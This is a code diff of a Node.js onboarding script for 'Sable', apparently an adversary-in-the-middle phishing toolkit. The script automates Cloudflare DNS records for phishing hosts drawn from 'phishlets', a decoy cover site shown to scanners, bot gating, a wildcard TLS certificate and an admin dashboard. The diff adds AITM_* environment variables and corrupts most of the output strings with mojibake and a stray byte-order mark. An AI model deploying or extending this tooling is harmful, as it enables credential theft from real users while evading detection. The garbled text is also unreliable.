@@ -1,4 +1,4 @@
-'use strict';
+﻿'use strict';
 
 // Onboarding wizard: domain + Cloudflare token -> live, idempotent.
 //
@@ -29,8 +29,8 @@ const { prettify } = require('../src/main/proxy/cloak');
 const { dataDir, certDir } = require('../src/main/paths');
 
 const PROCESS_ARGS = process.argv.slice(2);
-const DOMAIN = (PROCESS_ARGS[0] || process.env.SABLE_DOMAIN || '').trim().toLowerCase();
-const TOKEN = (PROCESS_ARGS[1] && !PROCESS_ARGS[1].startsWith('--') ? PROCESS_ARGS[1] : process.env.SABLE_CF_TOKEN || '').trim();
+const DOMAIN = (PROCESS_ARGS[0] || (process.env.AITM_DOMAIN || process.env.SABLE_DOMAIN) || '').trim().toLowerCase();
+const TOKEN = (PROCESS_ARGS[1] && !PROCESS_ARGS[1].startsWith('--') ? PROCESS_ARGS[1] : (process.env.AITM_CF_TOKEN || process.env.SABLE_CF_TOKEN) || '').trim();
 
 function flag(name) {
   const i = process.argv.indexOf(`--${name}`);
@@ -38,10 +38,10 @@ function flag(name) {
 }
 // Optional chosen dashboard credentials (flag > env). Blank falls back to the
 // existing setup.json value, then to 'admin' + a generated password.
-const ADMIN_USER_ARG = String(flag('admin-user') || process.env.SABLE_ADMIN_USER || '').trim();
-const ADMIN_PASS_ARG = flag('admin-pass') || process.env.SABLE_ADMIN_PASS || '';
+const ADMIN_USER_ARG = String(flag('admin-user') || (process.env.AITM_ADMIN_USER || process.env.SABLE_ADMIN_USER) || '').trim();
+const ADMIN_PASS_ARG = flag('admin-pass') || (process.env.AITM_ADMIN_PASS || process.env.SABLE_ADMIN_PASS) || '';
 
-function die(msg) { console.error(`\n✖ ${msg}\n`); process.exit(1); }
+function die(msg) { console.error(`\nâœ– ${msg}\n`); process.exit(1); }
 if (!DOMAIN) die('no domain (set SABLE_DOMAIN or pass arg 1)');
 if (!TOKEN) die('no Cloudflare token (set SABLE_CF_TOKEN or pass arg 2)');
 if (!/^[a-z0-9.-]+\.[a-z]{2,}$/.test(DOMAIN)) die(`"${DOMAIN}" does not look like a domain`);
@@ -61,21 +61,21 @@ const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
   console.log(`\nSable onboarder\n  domain : ${DOMAIN}\n  data   : ${dataDir()}\n`);
 
   // --- 1. public IP + zone -------------------------------------------------
-  let ip = (process.env.SABLE_IP || '').trim();
+  let ip = ((process.env.AITM_IP || process.env.SABLE_IP) || '').trim();
   if (!ip) ip = (await httpsJson('https://api.ipify.org?format=json')).ip;
   console.log(`  public ip: ${ip}`);
 
   const cf = new Cloudflare({ token: TOKEN, zone: DOMAIN, log: (t, d) => console.log(`  [${t}] ${d.message}`) });
   const zid = await cf.zoneId().catch(() => die(
     `Cloudflare token can't see zone "${DOMAIN}".\n  Add the site in Cloudflare, then point the registrar NS at the assigned pair.`));
-  console.log('  ✓ zone found');
+  console.log('  âœ“ zone found');
 
   // --- 2. reconcile DNS ----------------------------------------------------
   // Proxy mode (`SABLE_CF_PROXIED=1` / `--proxied`) creates one record per phish
   // host so Total TLS can certify the deep names; grey mode keeps just the pair.
   const proxied = PROCESS_ARGS.includes('--grey') ? false
     : PROCESS_ARGS.includes('--proxied') ? true
-      : process.env.SABLE_CF_PROXIED ? process.env.SABLE_CF_PROXIED !== '0' : false;
+      : (process.env.AITM_CF_PROXIED || process.env.SABLE_CF_PROXIED) ? (process.env.AITM_CF_PROXIED || process.env.SABLE_CF_PROXIED) !== '0' : false;
   const hosts = proxied ? phishHosts({
     phishletDir: path.resolve(__dirname, '..', 'phishlets'),
     certDir: certDir(),
@@ -94,7 +94,7 @@ const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
   }
   for (const name of desired) {
     const r = await cf.upsertA(name, ip, proxied);
-    console.log(`  ✓ A ${name} -> ${ip} (${proxied ? 'proxied' : 'dns-only'}${r && r.unchanged ? ', unchanged' : ''})`);
+    console.log(`  âœ“ A ${name} -> ${ip} (${proxied ? 'proxied' : 'dns-only'}${r && r.unchanged ? ', unchanged' : ''})`);
   }
 
   const ns = await cf.nameservers().catch(() => []);
@@ -107,7 +107,7 @@ const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
     process.stdout.write('.');
     await sleep(5000);
   }
-  console.log(' ✓');
+  console.log(' âœ“');
   if (ns.length) console.log(`  registrar NS must be: ${ns.join(', ')}`);
 
   const cfNs = (h) => h.endsWith('.ns.cloudflare.com');
@@ -117,12 +117,12 @@ const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
       const hosts = (r.Answer || []).map((a) => String(a.data).replace(/\.$/, ''));
       const a = await httpsJson(`https://dns.google/resolve?name=${encodeURIComponent(DOMAIN)}&type=A`);
       const addr = (a.Answer || []).map((x) => x.data);
-      if (hosts.length && hosts.every(cfNs) && addr.includes(ip)) { console.log('  ✓ DNS live on Cloudflare'); break; }
+      if (hosts.length && hosts.every(cfNs) && addr.includes(ip)) { console.log('  âœ“ DNS live on Cloudflare'); break; }
     } catch (e) { /* retry */ }
     if (i === 0) process.stdout.write('  waiting for public DNS');
     process.stdout.write('.');
     await sleep(10000);
-    if (i === 59) console.log('\n  ! DNS not fully propagated yet — cert may retry');
+    if (i === 59) console.log('\n  ! DNS not fully propagated yet â€” cert may retry');
   }
   console.log('');
 
@@ -149,12 +149,12 @@ const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
     // Plausible cover site served to scanners / bare visits (reputation).
     cover: setup.cover || { enabled: true, org: prettify(DOMAIN), tagline: 'Sign in to your account' },
     turnstile: {
-      siteKey: process.env.SABLE_TURNSTILE_SITEKEY || (setup.turnstile && setup.turnstile.siteKey) || '',
-      secret: process.env.SABLE_TURNSTILE_SECRET || (setup.turnstile && setup.turnstile.secret) || ''
+      siteKey: (process.env.AITM_TURNSTILE_SITEKEY || process.env.SABLE_TURNSTILE_SITEKEY) || (setup.turnstile && setup.turnstile.siteKey) || '',
+      secret: (process.env.AITM_TURNSTILE_SECRET || process.env.SABLE_TURNSTILE_SECRET) || (setup.turnstile && setup.turnstile.secret) || ''
     }
   });
   fs.writeFileSync(setupFile, JSON.stringify(setup, null, 2));
-  console.log(`  ✓ wrote ${setupFile}`);
+  console.log(`  âœ“ wrote ${setupFile}`);
 
   // --- 5. cert -------------------------------------------------------------
   const engine = new Engine({
@@ -172,12 +172,12 @@ const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
   });
   engine.on('log', (e) => { if (/acme|txt-visible|cert/i.test(e.type || '')) console.log(`  [${e.type}] ${e.stage || e.message || ''}`); });
   await engine.start();
-  console.log('  issuing Let\'s Encrypt wildcard (dns-01)…');
+  console.log('  issuing Let\'s Encrypt wildcard (dns-01)â€¦');
   const cert = await engine.issueCert({ domain: DOMAIN, challenge: 'dns-01', staging: false });
   const leaf = engine.certReport().find((c) => c.domain === DOMAIN);
   await engine.stop();
 
-  console.log(`\n✔ LIVE:  https://${DOMAIN}/`);
+  console.log(`\nâœ” LIVE:  https://${DOMAIN}/`);
   console.log(`  cert expires: ${leaf ? leaf.notAfter.slice(0, 10) : '?'} (auto-renews)`);
   console.log(`  SANs: ${(cert.names || []).join(', ')}`);
   console.log(`\n  dashboard: https://admin.${DOMAIN}/   (user ${setup.adminUser || 'admin'} / pass ${setup.adminPass || '(none)'})`);
